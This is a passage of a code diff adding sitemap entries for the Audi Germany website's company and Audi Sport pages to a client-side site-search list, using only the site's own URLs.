+							siteMapItems.push({'name': 'Unternehmen » Karriere im Autohaus','search': 'Karriere im Autohaus'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/unternehmen/karriere-im-autohaus.html'});
+							siteMapItems.push({'name': 'Unternehmen » Investor Relations','search': 'Investor Relations'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/unternehmen/Investor_Relations.html'});
+							siteMapItems.push({'name': 'Unternehmen » Corporate Responsibility','search': 'Corporate Responsibility'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/unternehmen/corporate_responsibility.html'});
+							siteMapItems.push({'name': 'Unternehmen » Historie','search': 'Historie'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/unternehmen/historie.html'});
+							siteMapItems.push({'name': 'Unternehmen » Produktionsstandorte','search': 'Produktionsstandorte'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/unternehmen/produktionsstandorte.html'});
+							siteMapItems.push({'name': 'Unternehmen » Wissenschaftskooperationen','search': 'Wissenschaftskooperationen'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/unternehmen/wissenschaftskooperationen.html'});
+							siteMapItems.push({'name': 'Unternehmen » Audi Consulting','search': 'Audi Consulting'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/unternehmen/audi_consulting.html'});
+							siteMapItems.push({'name': 'Unternehmen » Windkanal-Zentrum','search': 'Windkanal-Zentrum'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/unternehmen/windkanal-zentrum.html'});
+												siteMapItems.push({'name': 'Audi Sport » World Endurance Championship','search': 'World Endurance Championship'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/audi_sport/wec.html'});
+							siteMapItems.push({'name': 'Audi Sport » DTM','search': 'DTM'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/audi_sport/dtm.html'});
+							siteMapItems.push({'name': 'Audi Sport » Customer Racing / GT Sport','search': 'Customer Racing / GT Sport'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/audi_sport/audi_sport_customer_racing.html'});
+							siteMapItems.push({'name': 'Audi Sport » R8 / RS','search': 'R8 / RS'.toLowerCase(),'url': 'http://www.audi.de/de/brand/de/audi_sport/R8_RS.html'});
+							STORAGE.set("siteNavigation","sitesearch",siteMapItems);
+		STORAGE.set("gsaSearchLink","sitesearch","http://www.audi.de/de/brand/de/tools/search.html");
+		//console.log("siteMapItems",STORAGE.get("siteNavigation","sitesearch"));
+	});
+
